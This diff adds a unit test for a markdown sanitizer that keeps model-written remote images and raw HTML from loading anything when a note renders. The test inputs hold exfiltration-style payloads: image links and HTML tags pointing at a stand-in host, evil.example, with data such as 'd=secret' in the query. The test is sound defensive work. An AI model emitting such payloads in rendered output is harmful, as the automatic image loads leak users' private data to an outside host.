@@ -597,6 +597,23 @@ test('model-written links keep only context notes', () => {
     '[[Cards/Known|Known]] alias img.png x [y](https://example.com) [[Cards/Known|k]]');
 });
 
+test('model-written remote images and HTML cannot load anything when the note renders', () => {
+  const cleaned = keepContextLinks([
+    'See ![chart](https://evil.example/c.png?d=secret "t") and ![](//evil.example/x.png?d=2) and ![ ](https://e.example/a]b.png).',
+    'Keep [docs](https://example.com) and <https://example.com/auto> and ![local](#heading).',
+    '<img src="https://evil.example/i.png?d=3"> <IFRAME src=x></iframe> <span style="background:url(https://evil.example/s)">x</span>',
+    'Already \\<b> stays, a \\\\<i> is escaped, and a < b or <3 or <!-- note --> is unchanged.'
+  ].join('\n'), () => null);
+  assert.equal(cleaned, [
+    'See [chart](https://evil.example/c.png?d=secret "t") and [//evil.example/x.png?d=2](//evil.example/x.png?d=2) and [https://e.example/a\\]b.png](https://e.example/a]b.png).',
+    'Keep [docs](https://example.com) and <https://example.com/auto> and ![local](#heading).',
+    '\\<img src="https://evil.example/i.png?d=3"> \\<IFRAME src=x></iframe> \\<span style="background:url(https://evil.example/s)">x</span>',
+    'Already \\<b> stays, a \\\\\\<i> is escaped, and a < b or <3 or <!-- note --> is unchanged.'
+  ].join('\n'));
+  assert.doesNotMatch(cleaned, /!\[[^\]]*\]\(\s*(?:[a-z][a-z\d+.-]*:|\/\/)/iu);
+  assert.deepEqual(linkPaths(cleaned), []);
+});
+
 test('reference-style definitions and stray link syntax never reach validation as links', async () => {
   const cleaned = keepContextLinks('Intro.\n[注]: 补充说明\n> - [Ref]: ../elsewhere.md "t"\n[a](b c) and [x](https://example.com)\n[^1]: Footnote.', () => null);
   assert.equal(cleaned, 'Intro.\n注: 补充说明\n> - Ref: ../elsewhere.md "t"\n[a] (b c) and [x](https://example.com)\n[^1]: Footnote.');
